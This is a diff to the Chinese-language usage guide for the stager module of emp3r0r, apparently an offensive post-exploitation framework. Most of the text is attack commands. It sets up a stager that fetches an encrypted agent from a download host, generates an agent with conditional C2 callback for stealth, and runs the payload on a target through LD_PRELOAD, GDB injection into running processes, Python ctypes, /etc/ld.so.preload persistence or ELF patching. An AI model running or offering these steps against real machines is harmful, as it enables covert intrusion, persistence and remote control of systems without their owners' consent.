@@ -28,34 +28,44 @@ stager 通过 emp3r0r 控制台中的 `stager` 模块进行配置。
 
 ## 使用方法
 
-1.  **启动监听器**：确保您有一个 HTTP 监听器正在运行，用于提供加密的 agent payload。您可以使用独立监听器工具 `emp3r0r-listener`。
+1.  **启动监听器**：提供加密的 agent payload（可用 `emp3r0r-listener`）。
 2.  **配置 Stager**：
     ```bash
     use stager
     set DOWNLOAD_HOST 192.168.1.100
     set DOWNLOAD_PORT 8080
+    set DOWNLOAD_PATH /agent.enc
     set DOWNLOAD_KEY my_secret_key
     set BUILD_EXE no
+    set ARCH amd64
     run
     ```
-3.  **部署**：将生成 stager 二进制文件（例如 `stager.so` 或 `stager`）。将其上传到目标机器。
+    同时生成启用条件 C2 的 agent，只有指示器在线时才回连：
+    ```bash
+    generate --type linux_executable --arch amd64 \
+      --indicator https://example.com/ok.txt \
+      --indicator-wait-min 60 --indicator-wait-max 180
+    ```
+    （`--indicator-wait-max` 必须 > 0 才会启用条件 C2，详见 `generate -h`）。
+3.  **部署**：上传 `stager.so`（推荐）或 `stager` 到目标。
 4.  **执行**：
     - **共享对象 (`.so`)**：
-      - **LD_PRELOAD** (最简单)：注入到良性进程中。
+      - **LD_PRELOAD**（最简单）：
         ```bash
         LD_PRELOAD=./stager.so ls
         ```
-      - **GDB**：使用 GDB 注入到正在运行的进程中（需要 `ptrace` 权限）。
+      - **GDB** 注入（需要 `ptrace`）：
         ```bash
         gdb -n -q -batch -ex "attach <PID>" -ex "call dlopen(\"/path/to/stager.so\", 2)" -ex "detach" -ex "quit"
         ```
-      - **语言运行时**：使用 Python、Perl 或 Ruby 加载库。
+      - **语言运行时**：
         ```bash
         python3 -c 'import ctypes; ctypes.CDLL("./stager.so")'
         ```
-      - **持久化**：将路径添加到 `/etc/ld.so.preload`（需要 root 权限）以将其加载到每个新进程中。
-      - **ELF Patching**：使用 emp3r0r 中的 `elf_patch` 模块或 `patchelf` 等工具将 stager 添加为合法二进制文件的依赖项。
-    - **可执行文件**：直接运行：`./stager`
+      - **持久化**：写入 `/etc/ld.so.preload`（root），或用 `elf_patch` 给合法二进制加依赖。
+    - **可执行文件**：直接运行 `./stager`
+
+这样，stager 内存解密并启动 agent，agent 在指示器确认前不会连 C2，提升隐蔽性。
 
 ## 手动编译
 
